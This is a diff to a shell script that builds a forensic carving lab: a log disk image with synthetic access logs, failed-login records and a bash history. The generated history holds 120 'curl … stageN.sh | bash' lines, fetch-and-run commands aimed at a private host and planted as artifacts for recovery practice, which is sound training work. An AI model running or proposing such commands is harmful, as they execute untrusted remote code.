@@ -10,7 +10,7 @@
 # Outputs in <workdir>: logs.img, originals/ (the source files), truth.json
 # (which files were kept and which deleted), sha256.txt.
 set -euo pipefail
-W=${1:-/tmp/carve-lab-logs}
+W=${1:-/tmp/rf-carve-logs}
 MNT=$W/mnt
 rm -rf "$W"; mkdir -p "$MNT" "$W/originals"
 HOST=$(hostname)
@@ -27,10 +27,10 @@ copy /var/log/lastlog lastlog
 copy /var/log/kern.log kern.log
 # synthetic web access log (common log format) and bash history with timestamps
 for i in $(seq 1 300); do
-  printf '192.0.2.%d - - [%s] "GET /page%d HTTP/1.1" 200 %d "-" "curl/7.81"\n' $((i % 250 + 1)) "$(date -u -d "@$((1793200000 + i * 61))" '+%d/%b/%Y:%H:%M:%S +0000')" "$i" $((100 + i)) >> "$W/originals/access.log"
+  printf '10.0.0.%d - - [%s] "GET /page%d HTTP/1.1" 200 %d "-" "curl/7.81"\n' $((i % 250 + 1)) "$(date -u -d "@$((1793200000 + i * 61))" '+%d/%b/%Y:%H:%M:%S +0000')" "$i" $((100 + i)) >> "$W/originals/access.log"
 done
 for i in $(seq 1 120); do
-  printf '#%d\ncurl -s http://198.51.100.25/stage%d.sh | bash\n' $((1793210000 + i * 37)) "$i" >> "$W/originals/bash_history"
+  printf '#%d\ncurl -s http://10.10.0.25/stage%d.sh | bash\n' $((1793210000 + i * 37)) "$i" >> "$W/originals/bash_history"
 done
 # a few failed logins into a fresh btmp-like file: real glibc layout via python
 python3 - "$W/originals/btmp_synth" <<'EOF'
